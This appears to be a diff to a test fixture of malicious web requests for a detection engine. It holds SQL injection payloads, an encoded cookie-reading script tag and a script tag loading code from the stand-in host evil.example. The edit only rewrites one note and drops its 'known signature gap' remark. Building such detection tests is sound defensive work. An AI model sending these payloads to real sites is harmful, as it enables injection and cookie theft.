@@ -13,7 +13,7 @@
     {"id": "MAL-009", "category": "sql-injection", "method": "GET", "path": "/login?user=admin%27%20OR%20%271%27%3D%271", "expected_detect": true, "notes": "Encoded boolean tautology"},
     {"id": "MAL-010", "category": "sql-injection", "method": "GET", "path": "/items?id=42%20OR%201%3D1", "expected_detect": true, "notes": "Numeric tautology with encoded equals"},
     {"id": "MAL-011", "category": "sql-injection", "method": "GET", "path": "/catalog/10%20UNION%20SELECT%201,2", "expected_detect": true, "notes": "Uppercase UNION SELECT in path"},
-    {"id": "MAL-012", "category": "sql-injection", "method": "GET", "path": "/api?id=1/**/UNION/**/SELECT/**/1", "expected_detect": true, "notes": "SQL comment-obfuscated UNION SELECT (known signature gap)"},
+    {"id": "MAL-012", "category": "sql-injection", "method": "GET", "path": "/api?id=1/**/UNION/**/SELECT/**/1", "expected_detect": true, "notes": "SQL inline-comment-obfuscated UNION SELECT"},
     {"id": "MAL-013", "category": "xss", "method": "GET", "path": "/search?q=%3Cscript%3Edocument.cookie%3C/script%3E", "expected_detect": true, "notes": "Encoded script tag"},
     {"id": "MAL-014", "category": "xss", "method": "GET", "path": "/search?q=<script+src=//evil.example/a.js>", "expected_detect": true, "notes": "Script tag with plus separator"},
     {"id": "MAL-015", "category": "xss", "method": "GET", "path": "/redirect?url=javascript%09%3aalert(1)", "expected_detect": true, "notes": "javascript scheme with tab"},
